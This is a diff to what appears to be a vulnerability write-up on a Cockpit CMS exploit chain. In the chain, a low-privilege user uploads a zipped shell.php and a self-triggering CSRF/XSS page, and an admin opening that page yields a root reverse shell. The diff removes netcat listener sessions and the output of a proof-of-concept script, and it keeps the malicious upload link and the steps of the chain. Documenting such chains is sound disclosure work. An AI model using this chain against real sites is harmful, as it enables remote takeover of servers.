@@ -176,15 +176,6 @@ With `shell.php` now sitting in web root, hitting it triggers the reverse shell:
 
 
 
-```
-┌──(kali@kali)-[~/Desktop/CVE-Hunt/Cockpit]
-└─$ rlwrap nc -nlvp 4444
-listening on [any] 4444 ...
-connect to [192.168.1.9] from (UNKNOWN) [172.17.0.2] 44578
-/bin/sh: 0: can't access tty; job control turned off
-# id
-uid=0(root) gid=0(root) groups=0(root)
-```
 
 ![Terminal showing the uploaded shell.php and zip on disk](../evidence/image10.png)
 
@@ -222,18 +213,7 @@ Logged in as that low-privilege user, the automation script below runs the full 
 build `shell.php`+zip → upload zip → upload the self-triggering CSRF/XSS page → wait for an admin
 to open the link):
 
-```
-┌──(kali@kali)-[~/Desktop/CVE-Hunt/Cockpit]
-└─$ python3 xss_poc.py localhost 8080 user Passw0rd!
-[+] By Default netcat listener will be listening on port 4444 on 192.168.1.9
-[+] Login status: 200
-[+] Created shell.php and test.zip
-[+] Zip Upload Status: 200
-[+] XSS Upload status: 200
-[+] CSRF malicious file uploaded successfully
-[+] Link =  http://localhost:8080/storage/uploads/2026/10/28/test_uid_6ae272bbaf8e8.shtml
-[+] Waiting for administrator to execute the file
-```
+
 
 As admin, simply opening the uploaded link is enough: the page auto-fetches a fresh admin CSRF
 token and submits the unzip request on the admin's behalf:
@@ -241,14 +221,6 @@ token and submits the unzip request on the admin's behalf:
 `http://localhost:8080/storage/uploads/2026/10/28/test_uid_6ae272bbaf8e8.shtml`
 
 The listener catches a root shell again, this time triggered purely by the admin's browser:
-
-```
-└─$ rlwrap nc -nlvp 4444
-listening on [any] 4444 ...
-connect to [192.168.1.9] from (UNKNOWN) [172.17.0.2] 59048
-# id
-uid=0(root) gid=0(root) groups=0(root)
-```
 
 <!-- confirms: low-priv uploader + one admin page view = full RCE as root -->
 
